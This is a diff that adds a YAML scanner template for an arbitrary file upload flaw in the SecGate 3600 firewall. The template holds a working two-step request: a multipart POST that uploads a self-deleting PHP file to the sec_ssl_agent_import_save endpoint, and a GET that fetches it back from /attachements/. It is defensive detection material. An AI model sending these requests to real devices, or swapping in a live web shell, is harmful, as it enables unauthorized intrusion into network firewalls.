@@ -1,0 +1,102 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2389
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /?g=sec_ssl_agent_import_save
+    Headers: |-
+      Content-Type: multipart/form-data; boundary=----tsstesttsstesttsstes
+      SL-CE-SUID: 1057
+    PostData: |-
+      ------tsstesttsstesttsstes
+      Content-Disposition: form-data; name="reqfile"; filename="tsstestt.php"
+      Content-Type: text/plain
+
+      <?php echo "testvuln"; unlink(__FILE__); ?>
+
+      ------tsstesttsstesttsstes
+      Content-Disposition: form-data; name="submit_post"
+
+      sec_ssl_agent_import_save
+      ------tsstesttsstesttsstes--
+    AdditionalParams: ""
+    Remark: 第1步：来源 POC 原始请求（匹配语义原样保留）
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /attachements/tsstestt.php
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：来源 POC 原始请求（匹配语义原样保留）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: testvuln
+    Logic: ""
+    SpecialRules: []
+  - MatchType: status
+    ResponseIndex: 0
+    Target: status
+    Condition: equals
+    Content: "302"
+    Logic: ""
+    SpecialRules: []
+  - MatchType: status
+    ResponseIndex: 1
+    Target: status
+    Condition: equals
+    Content: "200"
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 网神 SecGate 3600 防火墙 -rootpath-任意文件上传_poc
+    Description: |-
+      判定依据：响应体包含 testvuln；状态码 302；状态码 200（沿用来源 POC 的匹配语义）。
+      特征随目标版本/部署变化时可能漏报；命中后建议人工复核确认。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: SecGate-3600-sec_ssl-upload
+  en:
+    Name: SecGate-3600-sec_ssl-upload
+    Description: |-
+      Judged with the source POC match semantics: response contains "testvuln" and status == 302 and status == 200.
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: SecGate-3600-secssl-uplo
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
